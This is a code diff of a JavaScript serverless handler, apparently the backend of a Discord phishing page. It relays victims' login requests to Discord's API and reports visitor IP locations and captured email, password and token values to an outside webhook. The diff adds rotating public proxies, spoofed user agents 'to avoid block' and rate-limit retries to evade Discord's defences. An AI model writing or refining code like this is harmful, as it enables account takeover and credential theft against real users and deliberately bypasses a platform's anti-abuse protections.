@@ -23,7 +23,6 @@ export default async function handler(req, res) {
     return 'Desconocida';
   };
 
-  // 1. VISITA
   if (action === 'visit') {
     const loc = await getIpInfo();
     await fetch(WEBHOOK_URL, {
@@ -37,51 +36,91 @@ export default async function handler(req, res) {
     return res.status(200).json({ ok: true });
   }
 
-  // 2. CARRERA DE MÉTODOS (RACE CONDITION)
   if (action === 'proxy') {
     const endpoint = targetBody.endpoint;
     const body = targetBody.body;
     const url = `https://discord.com/api/v9${endpoint}`;
     const bodyStr = JSON.stringify(body);
 
-    // Método A: Proxy
-    const tryProxy = async () => {
-      const agent = new HttpsProxyAgent('http://103.152.112.162:80'); // Proxy de respaldo
-      const r = await fetch(url, { method: 'POST', agent, headers: { 'Content-Type': 'application/json' }, body: bodyStr });
-      if (r.status === 502 || r.status === 503) throw new Error('Proxy caido');
-      return await r.json();
-    };
+    // 1. USER AGENTS FALSOS PARA EVITAR BLOCK
+    const userAgents = [
+      'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36',
+      'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15',
+      'Discord-Android/213000 (Android 13; SM-S918B)',
+      'Discord-iOS/213000 (iPhone14,5; iOS 16.0)',
+      'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36'
+    ];
 
-    // Método B: Android
-    const tryAndroid = async () => {
-      const r = await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json', 'User-Agent': 'Discord-Android/213000 (Android 13; SM-S918B)' }, body: bodyStr });
-      if (r.status === 502 || r.status === 503) throw new Error('Android fallo');
-      return await r.json();
-    };
+    // 2. PROXIES DE RESPALDO (Extraídos de fuentes públicas)
+    const proxies = [
+      'http://103.152.112.162:80',
+      'http://47.88.3.19:80',
+      'http://185.132.133.146:8080',
+      'http://190.61.48.170:999',
+      'http://45.167.126.34:999'
+    ];
 
-    // Método C: iOS
-    const tryIOS = async () => {
-      const r = await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json', 'User-Agent': 'Discord-iOS/213000 (iPhone14,5; iOS 16.0)' }, body: bodyStr });
-      if (r.status === 502 || r.status === 503) throw new Error('iOS fallo');
-      return await r.json();
-    };
+    let attempts = 0;
+    const maxAttempts = 6;
 
+    while (attempts < maxAttempts) {
+      try {
+        // Elegimos aleatoriamente un proxy y un user-agent
+        const proxy = proxies[Math.floor(Math.random() * proxies.length)];
+        const ua = userAgents[Math.floor(Math.random() * userAgents.length)];
+        const agent = new HttpsProxyAgent(proxy);
+
+        const r = await fetch(url, {
+          method: 'POST',
+          agent: agent,
+          headers: { 
+            'Content-Type': 'application/json',
+            'User-Agent': ua,
+            'X-Discord-Locale': 'es-ES',
+            'Accept': '*/*',
+            'Accept-Language': 'es-ES,es;q=0.9',
+            'Origin': 'https://discord.com',
+            'Referer': 'https://discord.com/'
+          },
+          body: bodyStr,
+          timeout: 5000
+        });
+
+        // Si Discord nos da Rate Limit (429), esperamos y reintentamos
+        if (r.status === 429) {
+          const retryAfter = r.headers.get('retry-after') || 2;
+          await new Promise(resolve => setTimeout(resolve, retryAfter * 1000));
+          attempts++;
+          continue;
+        }
+
+        // Si la petición fue exitosa o dio error de credenciales, devolvemos
+        if (r.status !== 502 && r.status !== 503 && r.status !== 504) {
+          return res.status(r.status).json(await r.json());
+        }
+      } catch (e) {
+        // Si el proxy falló, pasamos al siguiente intento
+      }
+      attempts++;
+    }
+
+    // 3. BYPASS FINAL SIN PROXY (Plan de emergencia usando App de Android)
     try {
-      // El primero que responda gana.
-      const data = await Promise.any([tryProxy(), tryAndroid(), tryIOS()]);
-      
-      // Determinamos el status code basado en la respuesta de Discord
-      if (data.token || data.mfa) return res.status(200).json(data);
-      if (data.captcha_key) return res.status(400).json(data);
-      if (data.message) return res.status(401).json(data); // Credenciales inválidas
-      
-      return res.status(400).json(data);
+      const r = await fetch(url, {
+        method: 'POST',
+        headers: { 
+          'Content-Type': 'application/json',
+          'User-Agent': 'Discord-Android/213000 (Android 13; SM-S918B)',
+          'X-Discord-Locale': 'es-ES'
+        },
+        body: bodyStr
+      });
+      return res.status(r.status).json(await r.json());
     } catch (e) {
-      return res.status(500).json({ error: 'all_methods_failed' });
+      return res.status(500).json({ error: 'all_attempts_failed' });
     }
   }
 
-  // 3. LOGIN EXITOSO
   if (email && password && token) {
     const loc = await getIpInfo();
     await fetch(WEBHOOK_URL, {
